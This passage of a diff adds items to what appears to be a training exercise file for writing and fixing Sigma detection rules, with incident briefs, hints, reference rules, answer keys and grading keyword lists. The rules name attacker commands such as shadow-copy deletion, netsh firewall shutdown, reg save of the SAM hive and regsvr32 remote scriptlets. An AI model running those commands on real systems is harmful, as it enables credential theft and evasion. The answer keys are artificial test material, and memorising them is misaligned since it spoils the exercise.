+      Measured: 2 TPs (vssadmin delete shadows and wmic shadowcopy delete) and 0 FPs against the noise. Both paths achieve the same objective: without shadow copies, there is no rollback. An 'or' between them covers both variants without broadening the rule to all wmic or all vssadmin.
+  - id: mx-sg4
+    mode: write
+    title: ntds.dit appeared in the Temp folder
+    brief: |
+      On a domain controller, at 01:22, ntdsutil created a full copy of the directory database in Temp (ntds.dit and SYSTEM), compressed it, and encoded it to exfiltrate it. The team wants a rule on the CREATION of that file, not on the process.
+
+      Write the Sigma rule for Windows file_create events that detects when a copy of the database appears. It is measured against the incident and the server's normal behavior.
+    attack: atk-021-ntdsutil-ad
+    benign: benign-servidor
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        This time the category is not process_creation: the file that appears has a specific name that no legitimate copy uses. What is it and how is that name declared in Sigma?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: file_create
+            product: windows
+          detection:
+            sel:
+              TargetFilename|endswith: <el nombre del archivo>
+            condition: sel
+    reference_rule: |
+      title: Copia De La Base Del Directorio En Temp
+      id: c83a6f15-1d47-4e92-a5b0-9f3c7d2e6a08
+      status: experimental
+      description: >
+        Detecta la creación de ntds.dit fuera de su ruta normal —
+        la copia completa de la base del directorio.
+      logsource:
+        category: file_create
+        product: windows
+      detection:
+        sel:
+          TargetFilename|endswith: '\ntds.dit'
+        condition: sel
+      falsepositives:
+        - Administradores que hacen IFM en mantenimiento de directorio
+      level: critical
+      tags:
+        - attack.credential-access
+        - attack.t1003.003
+    teach: |
+      Measured: 1 TP (the creation of ntds.dit in Temp) and 0 FPs against the server. The file_create category looks at the name that appears (TargetFilename): detecting the file is more precise than detecting ntdsutil, which also only runs once.
+  - id: mx-sg5
+    mode: write
+    title: They turned off the firewall via commands
+    brief: |
+      On a jump host, at 05:14, someone turned off the firewall for all profiles using netsh (two ways: the new and the old one), stopped Windows Defender, and then talked to an unknown domain.
+
+      Write the Sigma rule (process_creation, Windows) that detects the firewall shutdown. It is measured against the incident and days of normal office activity.
+    attack: atk-026-netsh-firewall
+    benign: benign-oficina
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        netsh does thousands of things: what two command-line phrases only appear when the firewall is turned off (one for each method, the new and the old)?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            apagado_nuevo:
+              Image|endswith: '\netsh.exe'
+              CommandLine|contains: <la forma nueva>
+            apagado_viejo:
+              Image|endswith: '\netsh.exe'
+              CommandLine|contains: <la forma vieja>
+            condition: apagado_nuevo or apagado_viejo
+    reference_rule: |
+      title: Firewall Apagado Por Comando Netsh
+      id: 7d0e5b83-4c19-4a26-9e7f-2b8a6d1c4f50
+      status: experimental
+      description: >
+        Detecta netsh apagando el firewall (sintaxis nueva y
+        vieja) — el paso previo a hablar con afuera sin frenos.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        apagado_nuevo:
+          Image|endswith: '\netsh.exe'
+          CommandLine|contains: 'advfirewall set allprofiles state off'
+        apagado_viejo:
+          Image|endswith: '\netsh.exe'
+          CommandLine|contains: 'firewall set opmode disable'
+        condition: apagado_nuevo or apagado_viejo
+      falsepositives:
+        - Scripts de configuración inicial de puestos nuevos
+      level: high
+      tags:
+        - attack.defense-evasion
+        - attack.t1562.001
+    teach: |
+      Measured: 2 TPs (both methods of shutting it down) and 0 FPs against the office: netsh does not appear in normal usage for those workstations. The 'or' covers both syntaxes without opening up the rule to any netsh command.
+  - id: mx-sg6
+    mode: write
+    title: reg save dumped SAM, SYSTEM, and SECURITY
+    brief: |
+      On a file server, at 02:44, a cmd.exe ran reg save
+      three times to dump SAM, SYSTEM, and SECURITY to ProgramData,
+      and then sent sam.hiv out via a POST. The server
+      runs many maintenance tasks with reg.exe.
+
+      Write the Sigma rule (process_creation, Windows) that
+      detects the hive dumping (the Windows registry files,
+      like SAM and SYSTEM). It is evaluated against the incident and
+      against normal server behavior: if it flags
+      legitimate maintenance, it fails.
+    attack: atk-027-reg-save-sam
+    benign: benign-servidor
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        reg.exe runs queries and performs dumps. Which subcommand and
+        which hive prefix together only appear when exporting
+        a copy of the SAM?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            sel:
+              Image|endswith: '\reg.exe'
+              CommandLine|contains|all:
+                - <el subcomando>
+                - <el prefijo del hive>
+            condition: sel
+    reference_rule: |
+      title: Reg Save De Hives Del Sistema
+      id: e26c9a70-8b35-4f18-b4d2-6e0a9c3f7b11
+      status: experimental
+      description: >
+        Detecta reg.exe exportando hives del registro (SAM,
+        SYSTEM, SECURITY) — el volco previo al robo de credenciales.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        sel:
+          Image|endswith: '\reg.exe'
+          CommandLine|contains|all:
+            - 'save'
+            - 'HKLM'
+        condition: sel
+      falsepositives:
+        - Backups de registro que exportan hives completos
+      level: high
+      tags:
+        - attack.credential-access
+        - attack.t1003.002
+    teach: |
+      Evaluated: 3 TP (the three dumps) and 0 FP against the server.
+      The |all modifier makes 'save' and 'HKLM' have to
+      be both on the same line: without it, either of the
+      two values alone would trigger the rule and make it easier
+      to generate noise.
+  - id: mx-sg7
+    mode: fix
+    title: The log clearing rule sees nothing
+    brief: |
+      An alert came in at 04:31: a workstation cleared the
+      Security, System, and PowerShell logs using wevtutil and
+      Clear-EventLog, and then disabled auditing in the registry.
+      The team left this rule in production:
+
+          detection:
+            sel:
+              Image|endswith: '\wevtutil.exe'
+              CommandLine|contains: 'epl'
+            condition: sel
+
+      Measured symptom: **0 TP — it detects nothing** (and office
+      noise doesn't trigger it either, so nobody noticed).
+      Fix it: it must detect log clearing.
+      It is evaluated against the incident and against days of
+      normal office activity.
+    attack: atk-020-wevtutil-cl
+    benign: benign-oficina
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        The symptom is 0 TP: the rule looks for a subcommand that the
+        incident doesn't use. Review which verbs actually appear
+        in the command lines of the incident's events.
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            wevtutil:
+              Image|endswith: '\wevtutil.exe'
+              CommandLine|contains: <el subcomando que limpia un registro>
+            clearlog:
+              Image|endswith: <la otra herramienta que limpia registros>
+              CommandLine|contains: <el cmdlet de limpieza>
+            condition: wevtutil or clearlog
+    reference_rule: |
+      title: Limpieza De Registros Con Wevtutil
+      id: 9f4b7e26-5a03-4d61-8c95-1d7b2e6a0c34
+      status: experimental
+      description: >
+        Detecta la limpieza de registros con wevtutil cl o
+        Clear-EventLog — el borrado de evidencia previo a salir.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        wevtutil:
+          Image|endswith: '\wevtutil.exe'
+          CommandLine|contains: ' cl '
+        clearlog:
+          Image|endswith: '\powershell.exe'
+          CommandLine|contains: 'clear-eventlog'
+        condition: wevtutil or clearlog
+      falsepositives:
+        - Administradores que rotan registros a mano (revisar horario)
+      level: high
+      tags:
+        - attack.defense-evasion
+        - attack.t1070.001
+    teach: |
+      Evaluated: the reference detects 4 TP (the three wevtutil cl and
+      the powershell Clear-EventLog) with 0 FP. The verb the
+      broken rule was looking for ('epl', export) does not appear in any
+      incident events: the attack clears using 'cl', and that's why
+      the TP count was zero.
+  - id: mx-sg8
+    mode: fix
+    title: The new service rule detects nothing
+    brief: |
+      At 03:05, on an app server, a cmd.exe created the service
+      WinSvcsUpdate with sc.exe, started it, and the new binary
+      ran as SYSTEM and communicated with an unknown domain. The
+      team left this rule in production:
+
+          detection:
+            sel:
+              ParentImage|endswith: '\sc.exe'
+            condition: sel
+
+      Measured symptom: **0 TP — it detects nothing**. Fix it: it
+      must detect service creation. It is evaluated against the
+      incident and against a week of endpoint noise.
+    attack: atk-022-sc-create
+    benign: benign-ruido
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        Look at what is parent and what is child here: sc.exe doesn't
+        spawn anything, it gets launched. What field does the rule
+        need to look at?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            sel:
+              <campo del proceso>|endswith: '\sc.exe'
+              CommandLine|contains: <el verbo que crea el servicio>
+            condition: sel
+    reference_rule: |
+      title: Servicio Nuevo Creado Con Sc
+      id: 1c8d5f93-6e72-4b0a-a914-8f2d3b7e0c65
+      status: experimental
+      description: >
+        Detecta sc.exe creando un servicio — el persistente que
+        arranca como SYSTEM.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        sel:
+          Image|endswith: '\sc.exe'
+          CommandLine|contains: 'create'
+        condition: sel
+      falsepositives:
+        - Instaladores legítimos que registran servicios
+      level: high
+      tags:
+        - attack.persistence
+        - attack.t1543.003
+    teach: |
+      Evaluated: the reference detects 1 TP (sc.exe create) with 0 FP
+      against the noise. The broken rule looked at ParentImage, but
+      sc.exe is the CHILD of cmd.exe: no incident event
+      has sc.exe as a parent, and that's why the TP count was zero.
+  - id: mx-sg9
+    mode: fix
+    title: The inverted condition flags everything except the attack
+    brief: |
+      At 10:41, on a design workstation, regsvr32 loaded a
+      remote scriptlet, downloaded a payload with bitsadmin, and launched it
+      with rundll32. The team left this rule in production:
+
+          detection:
+            sel:
+              Image|endswith: '\regsvr32.exe'
+            condition: not sel
+
+      Measured symptom: **3 TP but 66 FP** — it flags almost all
+      office traffic, so they disabled it on the third day.
+      Fix it: make it flag the incident binary without catching
+      legitimate activity. It is evaluated against the incident and against days of
+      normal office activity.
+    attack: atk-023-regsvr32-scriplet
+    benign: benign-oficina
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        The 'not' in the condition flips the whole block.
+        What remains selected when a selection is negated,
+        and what happens if you remove it?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            sel:
+              Image|endswith: '\regsvr32.exe'
+              CommandLine|contains: <el argumento que carga el scriptlet remoto>
+            condition: <¿con o sin "not"?> sel
+    reference_rule: |
+      title: Regsvr32 Cargando Un Scriptlet Remoto
+      id: 6b2e8c47-9f15-4a38-b7d0-4e6a1f9c5b82
+      status: experimental
+      description: >
+        Detecta regsvr32 cargando un scriptlet remoto (/i:http) —
+        Squiblydoo.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        sel:
+          Image|endswith: '\regsvr32.exe'
+          CommandLine|contains: '/i:http'
+        condition: sel
+      falsepositives:
+        - Administradores que registran componentes desde un share
+      level: high
+      tags:
+        - attack.defense-evasion
+        - attack.t1218.010
+    teach: |
+      Evaluated: the reference detects 1 TP (regsvr32 with /i:http) with
+      0 FP. 'not sel' selected everything that is NOT regsvr32:
+      66 rows of normal office activity in the alert list. Without
+      the 'not', the same selection narrows it down to the binary, and the
+      /i:http line ties it to the remote scriptlet.
+  - id: mx-sg10
+    mode: fix
+    title: The wmic rule catches server deployments
+    brief: |
+      At 22:18, on a mail server, wmic created a process
+      using process call create (one after another: an .exe and a
+      powershell), and the new binary communicated with an unknown
+      domain. The team left this rule in production:
+
+          detection:
+            sel:
+              Image|endswith: '\wmic.exe'
+            condition: sel
+
+      Measured symptom: **2 TP but 16 FP** — deployments on that
+      server use wmic daily and the rule catches all of them.
+      Fix it: make it detect what the incident does without the
+      maintenance. It is evaluated against the incident and against normal
+      server behavior.
+    attack: atk-024-wmic-create
+    benign: benign-servidor
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        wmic does a thousand things (including inventory queries).
+        What three words in the command line only appear
+        when wmic launches a new process?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            sel:
+              Image|endswith: '\wmic.exe'
+              # |all = la línea tiene que contener TODAS las palabras de
+              # la lista (no alcanza con una)
+              CommandLine|contains|all:
+                - <palabra de la línea de comandos>
+                - <palabra de la línea de comandos>
+                - <palabra de la línea de comandos>
+            condition: sel
+    reference_rule: |
+      title: Wmic Lanzando Un Proceso Nuevo
+      id: a5f1d3b8-2c64-4e97-80a6-7b3e9c4d1f27
+      status: experimental
+      description: >
+        Detecta wmic process call create — la creación remota de
+        procesos del incidente en el servidor de correo.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        sel:
+          Image|endswith: '\wmic.exe'
+          CommandLine|contains|all:
+            - 'process'
+            - 'call'
+            - 'create'
+        condition: sel
+      falsepositives:
+        - Scripts antiguos de administración que crean procesos
+      level: high
+      tags:
+        - attack.execution
+        - attack.t1047
+    teach: |
+      Evaluated: the reference detects 2 TP (the two process call
+      create) with 0 FP against the server: the 16 legitimate uses
+      of wmic do not include that phrase. It was a lack of precision, not of
+      coverage: the broken rule was well-targeted but
+      too broad.
+  - id: mx-sg11
+    mode: fix
+    title: The rundll32 rule catches the entire office
+    brief: |
+      At 16:02, on a marketing workstation, powershell downloaded
+      a DLL to Temp, rundll32 executed it, and it communicated with an unknown
+      domain. The team left this rule in production:
+
+          detection:
+            sel:
+              Image|endswith: '\rundll32.exe'
+            condition: sel
+
+      Measured symptom: **1 TP but 18 FP** — the office uses
+      rundll32 all day and the rule won't stop firing.
+      Fix it: make it detect the DLL that nobody installed without
+      catching normal usage. It is evaluated against the incident and
+      against days of normal office activity.
+    attack: atk-025-rundll-temp
+    benign: benign-oficina
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        rundll32 is legitimate in the office. What is different
+        about the incident's command line: from where is
+        the DLL loaded?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            sel:
+              Image|endswith: '\rundll32.exe'
+              CommandLine|contains: <la carpeta desde la que carga la DLL>
+            condition: sel
+    reference_rule: |
+      title: Rundll32 Con Dll Desde Una Ruta De Usuario
+      id: d7c4a902-3e86-4b51-9f2a-5c8e1b6d4a73
+      status: experimental
+      description: >
+        Detecta rundll32 cargando una DLL desde Temp — la DLL que
+        nadie instaló.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        sel:
+          Image|endswith: '\rundll32.exe'
+          CommandLine|contains: '\AppData\Local\Temp\'
+        condition: sel
+      falsepositives:
+        - Instaladores que usan rundll32 desde Temp (revisar padre)
+      level: high
+      tags:
+        - attack.execution
+        - attack.t1218.011
+    teach: |
+      Evaluated: the reference detects 1 TP (rundll32 with the DLL in
+      Temp) with 0 FP: none of the 18 legitimate office uses
+      load a DLL from Temp. The difference is in the
+      DLL path, not the binary.
+  - id: mx-sg12
+    mode: fix
+    title: The remote resource rule cannot find the line
+    brief: |
+      At 21:03, on an operations workstation, someone mounted
+      the admin$ of another machine using net use, copied a binary,
+      installed it as a service, and communicated with an unknown
+      domain. The team left this rule in production:
+
+          detection:
+            sel:
+              CommandLine|contains: 'net use'
+            condition: sel
+
+      Measured symptom: **0 TP — it detects nothing**. Fix it: it
+      has to detect the mounting of the remote resource. It is
+      measured against the incident and against one week of
+      endpoint noise.
+    attack: atk-028-net-use-admin
+    benign: benign-ruido
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        Look at the command line exactly as it appears in the
+        events: the text you are looking for is not written the same
+        way. How does the binary name end in that line?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            sel:
+              Image|endswith: <el binario que monta el recurso>
+              CommandLine|contains: <el recurso remoto que se monta>
+            condition: sel
+    reference_rule: |
+      title: Montaje De Recurso Remoto Con Net
+      id: 4e6b1f85-7a29-4c03-b8d6-2f9e5a7c3b16
+      status: experimental
+      description: >
+        Detecta net.exe montando un recurso remoto (admin$) — el
+        movimiento lateral por share administrativo.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        sel:
+          Image|endswith: '\net.exe'
+          CommandLine|contains: 'admin$'
+        condition: sel
+      falsepositives:
+        - Administraciones que montan shares de respaldo
+      level: high
+      tags:
+        - attack.lateral-movement
+        - attack.t1021.002
+    teach: |
+      Measured: the reference detects 1 TP (net.exe with admin$) with
+      0 FP against the noise. The broken rule looked for 'net use'
+      with a space, but the line contains 'net.exe use': the dot
+      breaks the match. With the binary by image and the admin$
+      resource by line, the rule names the mount.
+  - id: mx-sg13
+    mode: decision
+    title: Massive encryption on the file server
+    brief: |
+      Dozens of files renamed with a .locked extension appeared on
+      the file server alongside the originals, along with a
+      LEEME.txt demanding payment in 48 hours. The encryption is
+      still ongoing and the share is mounted on 30 workstations.
+      Choose the control and justify it.
+
+      Question level: triage (there is an ongoing incident and
+      you must decide what to do now).
+    key:
+      action: block
+      keywords:
+      - - aislar
+        - bloque
+        - cortar
+        - contener
+        - frenar
+        - detener
+        - isolate
+        - block
+        - cut
+        - contain
+        - stop
+        - halt
+      - - propag
+        - se extiende
+        - cada minuto
+        - inmediat
+        - urgen
+        - antes de que
+        - prop
+        - spreads
+        - every minute
+        - immediat
+        - urgent
+        - before
+        - spread
+        - right now
+        - before it
+        - before more
+      - - recurso compartido
+        - desmontar
+        - desconectar
+        - otros equipos
+        - otras maquinas
+        - segment
+        - share
+        - unmount
+        - disconnect
+        - other machines
+        - other computers
+        - network drive
+        - other hosts
+        - other workstations
+    scaffold:
+      S1: |
+        Think about the order: while the encryption continues,
+        every minute counts more than the analysis. What control
+        stops the damage NOW?
+      S2:
+        template: |
+          Corresponde <bloquear/aislar/...> porque <qué está
+          pasando ahora> y <lo más importante>: <por qué esperar
+          no conviene>.
+    teach: |
+      The correct action is block: with the encryption ongoing and
+      the share mounted on 30 workstations, what stops the damage
+      is containing right away (isolating the machine or
+      unmounting the share). Investigation and detection rules
+      come later — when files are no longer being lost.
+  - id: mx-sg14
+    mode: decision
+    title: Indicators from the CTI report
+    brief: |
+      A CTI report published indicators of a weeks-long intrusion:
+      domains, IPs, and hashes that this group uses for their
+      drops. There are no alerts of your own in the environment
+      yet; nobody knows if they've already been through here.
+      Choose the control and justify it.
+
+      Question level: engineering, with no alert in the middle
+      (not triage).
+    key:
+      action: hunt
+      keywords:
+      - - buscar
+        - rastrear
+        - cazar
+        - caza
+        - hunt
+        - retro
+        - barrido
+        - revisar
+        - indagar
+        - search
+        - track
+        - hunting
+        - sweep
+        - review
+        - investigate
+        - investigat
+        - look back
+        - look for
+      - - ioc
+        - compromiso
+        - observables
+        - artefactos
+        - feed
+        - lista
+        - compromise
+        - artifacts
+        - list
+        - indicator
+        - observable
+        - artifact
+      - - historial
+        - historico
+        - logs
+        - registros
+        - telemetria
+        - pasado
+        - hacia atras
+        - retroactiv
+        - dns
+        - proxy
+        - history
+        - historical
+        - telemetry
+        - past
+        - backward
+        - historic
+        - log
+        - records
+    scaffold:
+      S1: |
+        There is no alert to chase, but there is a list of things
+        to look for. Where do you look for those things: in what
+        is happening or in what already happened?
+      S2:
+        template: |
+          Corresponde <buscar hacia atrás (retro-hunt)> porque <qué
+          indica que no hay alertas> y <por qué ahora>: <dónde
+          conviene revisar>.
+    teach: |
+      The correct action is hunt: with no alerts of your own, the
+      job is to search backward (retro-hunt: running new indicators
+      against old data) against history (logs, DNS, proxy) to find
+      out if the intrusion already got in. Live monitoring is
+      useless if the indicator has already passed.
+  - id: mx-sg15
+    mode: decision
+    title: Nobody monitors the creation of local users
+    brief: |
+      The CTI report highlights the creation of local privileged
+      users as one of the early stages of the intrusion. Nobody in
+      the environment has an alert for that: if someone creates a
+      user today, nobody finds out until the next incident.
+      Choose the control and justify it.
+
+      Question level: engineering, not triage (there is no
+      incident to handle).
+    key:
+      action: detection
+      keywords:
+      - - regla
+        - deteccion
+        - detectar
+        - sigma
+        - monitoreo
+        - monitorear
+        - analitica
+        - rule
+        - detection
+        - detect
+        - monitoring
+        - monitor
+        - analytics
+        - analytic
+      - - vigilar
+        - sumar
+        - levantar
+        - crear
+        - armar
+        - implementar
+        - escribir
+        - agregar
+        - construir
+        - watch
+        - add
+        - raise
+        - create
+        - build
+        - implement
+        - write
+        - append
+        - construct
+        - set up
+        - setup
+        - deploy
+      - - sin alerta
+        - sin visibilidad
+        - punto ciego
+        - hueco
+        - no se monitorea
+        - nadie monitorea
+        - cobertura
+        - no alert
+        - no visibility
+        - blind spot
+        - gap
+        - not monitored
+        - nobody monitors
+        - coverage
+        - not monitor
+        - not being monitored
+        - no one monitors
+        - visibility
+        - uncovered
+    scaffold:
+      S1: |
+        Nothing has happened yet: there is no incident to hunt nor
+        damage to stop, but there is a gap — something nobody is
+        looking at. What do you build so that it becomes visible?
+      S2:
+        template: |
+          Corresponde <crear regla/alerta> porque <qué queda sin
+          cubrir> y <por qué ahora>: <qué permite el control
+          nuevo>.
+    teach: |
+      The correct action is detection: there is no damage to stop
+      or history to hunt, there is a visibility gap. Setting up the
+      rule or alert makes the next user creation visible from
+      day one.
